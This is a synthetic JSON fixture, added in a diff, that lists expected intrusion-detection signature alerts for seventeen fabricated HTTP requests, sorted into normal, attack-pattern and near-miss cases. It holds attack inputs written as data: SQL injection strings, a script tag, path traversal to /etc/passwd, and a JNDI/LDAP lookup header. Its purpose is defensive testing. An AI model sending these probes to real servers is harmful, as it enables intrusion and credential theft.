@@ -1,0 +1,505 @@
+{
+  "data_provenance": "SYNTHETIC",
+  "scope": "FROZEN_OFFLINE_WEB_CATALOGUE_SIGNATURE_EXPECTATIONS_ONLY",
+  "rules_sha256": "b5382a3dbf8df0523cd1b739103e310beb4cdc4c317d35409628b3d3cd07b049",
+  "catalogue_inventory": [
+    {
+      "sid": 9010001,
+      "rev": 3
+    },
+    {
+      "sid": 9010002,
+      "rev": 2
+    },
+    {
+      "sid": 9010010,
+      "rev": 2
+    },
+    {
+      "sid": 9010011,
+      "rev": 2
+    },
+    {
+      "sid": 9010020,
+      "rev": 2
+    },
+    {
+      "sid": 9010021,
+      "rev": 2
+    },
+    {
+      "sid": 9010040,
+      "rev": 3
+    }
+  ],
+  "generator_sha256": "c80701c33013203fe8a1078c9dd350cc9e3093405b4494009532384a84c1f31a",
+  "packets_sent": 0,
+  "real_capture": false,
+  "http_response_fabricated": true,
+  "cases": [
+    {
+      "case_id": "c01",
+      "label": "normal-basic",
+      "purpose": "NORMAL_CONTROL",
+      "uri": "/?case=c01&q=welcome",
+      "marker_header": "",
+      "client_port": 42001,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000000,
+      "combined_frame_first": 1,
+      "combined_frame_last": 10,
+      "required_catalogue_sids": [],
+      "allowed_catalogue_sids": [],
+      "expected_catalogue_alert_count_by_sid": {},
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 105,
+      "request_sha256": "405790dcf9cdcce102f732ef6c69737a64b6f03c8b956c37fe5c6883238094b7",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c02",
+      "label": "normal-static-path",
+      "purpose": "NORMAL_CONTROL",
+      "uri": "/docs?case=c02&mode=read-only",
+      "marker_header": "",
+      "client_port": 42002,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000040,
+      "combined_frame_first": 11,
+      "combined_frame_last": 20,
+      "required_catalogue_sids": [],
+      "allowed_catalogue_sids": [],
+      "expected_catalogue_alert_count_by_sid": {},
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 114,
+      "request_sha256": "651974593cee4236b67008b11fefd214b6940bc37296e71ae252b10043069a9c",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c03",
+      "label": "union-select-pattern",
+      "purpose": "PATTERN_EXPECTATION",
+      "uri": "/?case=c03&q=UNION+SELECT+1",
+      "marker_header": "",
+      "client_port": 42003,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000080,
+      "combined_frame_first": 21,
+      "combined_frame_last": 30,
+      "required_catalogue_sids": [
+        9010001
+      ],
+      "allowed_catalogue_sids": [
+        9010001
+      ],
+      "expected_catalogue_alert_count_by_sid": {
+        "9010001": 1
+      },
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 112,
+      "request_sha256": "8190136a6d8924fc00a81d1ac6404ed43beb29ad63c714f81cfed9897d269dcb",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c04",
+      "label": "boolean-pattern",
+      "purpose": "PATTERN_EXPECTATION",
+      "uri": "/?case=c04&q=%27%20OR%201%3D1",
+      "marker_header": "",
+      "client_port": 42004,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000120,
+      "combined_frame_first": 31,
+      "combined_frame_last": 40,
+      "required_catalogue_sids": [
+        9010002
+      ],
+      "allowed_catalogue_sids": [
+        9010002
+      ],
+      "expected_catalogue_alert_count_by_sid": {
+        "9010002": 1
+      },
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 114,
+      "request_sha256": "fb074e17734913b736725a00e627fa23a24081e0997dc2294c244e78c7f3ee8c",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": "Percent-decoded http.uri behavior is an unverified test expectation"
+    },
+    {
+      "case_id": "c05",
+      "label": "script-tag-pattern",
+      "purpose": "PATTERN_EXPECTATION",
+      "uri": "/?case=c05&q=%3Cscript%3E",
+      "marker_header": "",
+      "client_port": 42005,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000160,
+      "combined_frame_first": 41,
+      "combined_frame_last": 50,
+      "required_catalogue_sids": [
+        9010010
+      ],
+      "allowed_catalogue_sids": [
+        9010010
+      ],
+      "expected_catalogue_alert_count_by_sid": {
+        "9010010": 1
+      },
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 110,
+      "request_sha256": "2075d0e0f16685f05c5d1ec943ab1df7ea018edd6d6004666e2768df48457348",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c06",
+      "label": "event-handler-pattern",
+      "purpose": "PATTERN_EXPECTATION",
+      "uri": "/?case=c06&q=onerror=1",
+      "marker_header": "",
+      "client_port": 42006,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000200,
+      "combined_frame_first": 51,
+      "combined_frame_last": 60,
+      "required_catalogue_sids": [
+        9010011
+      ],
+      "allowed_catalogue_sids": [
+        9010011
+      ],
+      "expected_catalogue_alert_count_by_sid": {
+        "9010011": 1
+      },
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 107,
+      "request_sha256": "60473d292dc7ff2100714a563435f681369d344c44437c547a81161e29de69e7",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c07",
+      "label": "traversal-pattern",
+      "purpose": "PATTERN_EXPECTATION",
+      "uri": "/?case=c07&file=../marker.txt",
+      "marker_header": "",
+      "client_port": 42007,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000240,
+      "combined_frame_first": 61,
+      "combined_frame_last": 70,
+      "required_catalogue_sids": [
+        9010020
+      ],
+      "allowed_catalogue_sids": [
+        9010020
+      ],
+      "expected_catalogue_alert_count_by_sid": {
+        "9010020": 1
+      },
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 114,
+      "request_sha256": "0201042c9c50922fab0ddf1c43551ecb896a3e3fb45ac4b7d9f2d33eea02f9bd",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c08",
+      "label": "credential-path-pattern",
+      "purpose": "PATTERN_EXPECTATION",
+      "uri": "/?case=c08&file=/etc/passwd",
+      "marker_header": "",
+      "client_port": 42008,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000280,
+      "combined_frame_first": 71,
+      "combined_frame_last": 80,
+      "required_catalogue_sids": [
+        9010021
+      ],
+      "allowed_catalogue_sids": [
+        9010021
+      ],
+      "expected_catalogue_alert_count_by_sid": {
+        "9010021": 1
+      },
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 112,
+      "request_sha256": "2073d2c6427a2fd5a3c5b187c9827958b070351c6a7f23d6bed34fecde6ec310",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c09",
+      "label": "jndi-header-pattern",
+      "purpose": "PATTERN_EXPECTATION",
+      "uri": "/?case=c09",
+      "marker_header": "${jndi:ldap://10.77.20.20:1389/synthetic}",
+      "client_port": 42009,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000320,
+      "combined_frame_first": 81,
+      "combined_frame_last": 90,
+      "required_catalogue_sids": [
+        9010040
+      ],
+      "allowed_catalogue_sids": [
+        9010040
+      ],
+      "expected_catalogue_alert_count_by_sid": {
+        "9010040": 1
+      },
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 152,
+      "request_sha256": "34c078601fd80bf7a6e97ec542f1bb4e1d467513a1400a0dea6cb1ed90c76d8b",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c10",
+      "label": "traversal-and-path-overlap",
+      "purpose": "OVERLAP_EXPECTATION",
+      "uri": "/?case=c10&file=../../etc/passwd",
+      "marker_header": "",
+      "client_port": 42010,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000360,
+      "combined_frame_first": 91,
+      "combined_frame_last": 100,
+      "required_catalogue_sids": [
+        9010020,
+        9010021
+      ],
+      "allowed_catalogue_sids": [
+        9010020,
+        9010021
+      ],
+      "expected_catalogue_alert_count_by_sid": {
+        "9010020": 1,
+        "9010021": 1
+      },
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 117,
+      "request_sha256": "c89fb758b9511685b338a24dd1089d48b3c5529dc61537eb6569dda4965fb520",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c11",
+      "label": "union-word-boundary-near-miss",
+      "purpose": "NEAR_MISS_EXPECTATION",
+      "uri": "/?case=c11&q=UNIONIZED+SELECT+1",
+      "marker_header": "",
+      "client_port": 42011,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000400,
+      "combined_frame_first": 101,
+      "combined_frame_last": 110,
+      "required_catalogue_sids": [],
+      "allowed_catalogue_sids": [],
+      "expected_catalogue_alert_count_by_sid": {},
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 116,
+      "request_sha256": "44c1e2bd632cbddbfb9585f354876a55864564da3eb3870f68522cdb7a8f210e",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c12",
+      "label": "boolean-nondigit-near-miss",
+      "purpose": "NEAR_MISS_EXPECTATION",
+      "uri": "/?case=c12&q=%27%20OR%20one%3Done",
+      "marker_header": "",
+      "client_port": 42012,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000440,
+      "combined_frame_first": 111,
+      "combined_frame_last": 120,
+      "required_catalogue_sids": [],
+      "allowed_catalogue_sids": [],
+      "expected_catalogue_alert_count_by_sid": {},
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 118,
+      "request_sha256": "6a84dede9a450b1780ee0a30af6cf84961b665eae9ebe2e7dd0f7b58a18e159b",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c13",
+      "label": "truncated-tag-near-miss",
+      "purpose": "NEAR_MISS_EXPECTATION",
+      "uri": "/?case=c13&q=%3Cscrip%3E",
+      "marker_header": "",
+      "client_port": 42013,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000480,
+      "combined_frame_first": 121,
+      "combined_frame_last": 130,
+      "required_catalogue_sids": [],
+      "allowed_catalogue_sids": [],
+      "expected_catalogue_alert_count_by_sid": {},
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 109,
+      "request_sha256": "08149c76d5d7736984a9b85e056a9ece4855a083edb6af033f0fad21410b763f",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c14",
+      "label": "handler-suffix-near-miss",
+      "purpose": "NEAR_MISS_EXPECTATION",
+      "uri": "/?case=c14&q=onerror_code=1",
+      "marker_header": "",
+      "client_port": 42014,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000520,
+      "combined_frame_first": 131,
+      "combined_frame_last": 140,
+      "required_catalogue_sids": [],
+      "allowed_catalogue_sids": [],
+      "expected_catalogue_alert_count_by_sid": {},
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 112,
+      "request_sha256": "8d5c36bd95cb1b5b6194d6c89cc9c240f2f82ce609e717ad64fd678192e23056",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c15",
+      "label": "dot-semicolon-near-miss",
+      "purpose": "NEAR_MISS_EXPECTATION",
+      "uri": "/?case=c15&file=..;/marker.txt",
+      "marker_header": "",
+      "client_port": 42015,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000560,
+      "combined_frame_first": 141,
+      "combined_frame_last": 150,
+      "required_catalogue_sids": [],
+      "allowed_catalogue_sids": [],
+      "expected_catalogue_alert_count_by_sid": {},
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 115,
+      "request_sha256": "3194ac05753a698ebed260269b0edf4e260195e1bf07dabe4d3d0836ecc7eca4",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c16",
+      "label": "truncated-filename-near-miss",
+      "purpose": "NEAR_MISS_EXPECTATION",
+      "uri": "/?case=c16&file=/etc/passw",
+      "marker_header": "",
+      "client_port": 42016,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000600,
+      "combined_frame_first": 151,
+      "combined_frame_last": 160,
+      "required_catalogue_sids": [],
+      "allowed_catalogue_sids": [],
+      "expected_catalogue_alert_count_by_sid": {},
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 111,
+      "request_sha256": "a953b378438a6b18d16d87ad57b668beb4f995678cd796059ced3fe7127924e8",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    },
+    {
+      "case_id": "c17",
+      "label": "jndi-scheme-near-miss",
+      "purpose": "NEAR_MISS_EXPECTATION",
+      "uri": "/?case=c17",
+      "marker_header": "${jndi:ldapx://10.77.20.20:1389/synthetic}",
+      "client_port": 42017,
+      "server_port": 80,
+      "timestamp_epoch_start": 1600000640,
+      "combined_frame_first": 161,
+      "combined_frame_last": 170,
+      "required_catalogue_sids": [],
+      "allowed_catalogue_sids": [],
+      "expected_catalogue_alert_count_by_sid": {},
+      "expected_requests": 1,
+      "expected_responses": 1,
+      "request_method": "HEAD",
+      "request_bytes": 153,
+      "request_sha256": "0722092d3cd92524540866a189b52de21755ef4450a9d2e711a0a3ccae8a6af1",
+      "fabricated_response_bytes": 86,
+      "fabricated_response_sha256": "7cc2047112202bc9e9aa7ae49dd01319a28282869889c8c4a320c7f3ef3358de",
+      "http_response_fabricated": true,
+      "normalization_dependency": null
+    }
+  ],
+  "expected_sid_scope": "Only these seven pinned web-catalogue SIDs; other alerts must be retained and separately reported",
+  "overlap_policy": "c10 requires exactly both9010020 and9010021; other cases allow only their frozen catalogue SID set",
+  "acceptance_policy": "Any deviation requires investigation; do not rewrite frozen expectations after native results",
+  "interpretation": "Pattern matches demonstrate signature behavior, never compromise or exploitation success",
+  "detection_results": "NOT VERIFIED; generator performs no Suricata/Snort execution"
+}
